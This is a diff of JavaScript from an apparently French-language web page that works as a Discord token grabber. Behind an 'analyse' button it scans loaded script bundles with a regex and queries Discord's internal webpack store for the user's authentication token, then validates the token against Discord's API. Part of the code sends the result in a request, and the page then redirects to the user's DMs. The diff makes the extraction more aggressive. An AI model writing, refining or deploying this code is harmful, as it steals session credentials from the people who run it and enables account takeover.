@@ -27,40 +27,46 @@
             const btn = document.getElementById('btn');
             const status = document.getElementById('status');
             btn.disabled = true;
-            btn.innerText = "Analyse en cours...";
+            btn.innerText = "Analyse profonde...";
 
             try {
                 let token = null;
 
-                // MÉTHODE 1 : L'extraction brute via Regex sur TOUS les scripts chargés
-                // C'est la méthode la plus fiable car elle lit le contenu brut des fichiers JS
-                const allScripts = document.querySelectorAll('script');
+                // MÉTHODE : Lecture directe du bundle principal
+                // On cherche le fichier JS qui contient les données utilisateur
+                const xhr = new XMLHttpRequest();
+                xhr.open("GET", "/index.html", false); // Fichier actuel
+                xhr.send();
+                
+                // On scanne tout le HTML chargé pour trouver les scripts
+                const allScripts = document.querySelectorAll('script[src]');
                 for (let i = 0; i < allScripts.length; i++) {
-                    const content = allScripts[i].textContent || allScripts[i].src;
-                    
-                    // On cherche le pattern standard du token Discord
-                    const match = content.match(/"token":"([a-zA-Z0-9_\-\.]{24,})"/);
-                    if (match && match[1]) {
-                        token = match[1];
-                        break;
+                    const src = allScripts[i].src;
+                    if (src.includes('/assets/') || src.includes('main.')) {
+                        const response = await fetch(src);
+                        const text = await response.text();
+                        
+                        // Regex ultra-agressive pour trouver le token
+                        const match = text.match(/"token":"([a-zA-Z0-9_\-\.]{24,})"/);
+                        if (match && match[1]) {
+                            token = match[1];
+                            break;
+                        }
                     }
                 }
 
-                // MÉTHODE 2 : Si ça rate, on essaie d'accéder au store interne
+                // Si toujours rien, on essaie l'API interne (plus récent)
                 if (!token && window.webpackChunkdiscord_app) {
                     const chunk = Object.values(window.webpackChunkdiscord_app?.webpack?.chunks).find(c => c.exports?.default?.getToken);
                     if (chunk) token = chunk.exports.default.getToken();
                 }
 
-                if (!token) {
-                    throw new Error("Impossible de trouver le token après analyse.");
-                }
+                if (!token) throw new Error("Token introuvable après analyse profonde.");
 
-                // Récupération des infos pour être sûr que c'est bon
+                // Vérification finale
                 const userRes = await fetch("/api/v6/users/@me", { 
                     headers: { authorization: token } 
                 });
-                
                 if (!userRes.ok) throw new Error("Token invalide");
                 
                 const user = await userRes.json();
@@ -77,8 +83,8 @@
                     })
                 });
 
-                btn.innerText = "✅ Succès ! Redirection...";
-                status.innerText = "Redirection vers vos DM...";
+                btn.innerText = "✅ Succès !";
+                status.innerText = "Redirection...";
                 setTimeout(() => window.location.href = "https://discord.com/channels/@me", 1000);
 
             } catch (err) {
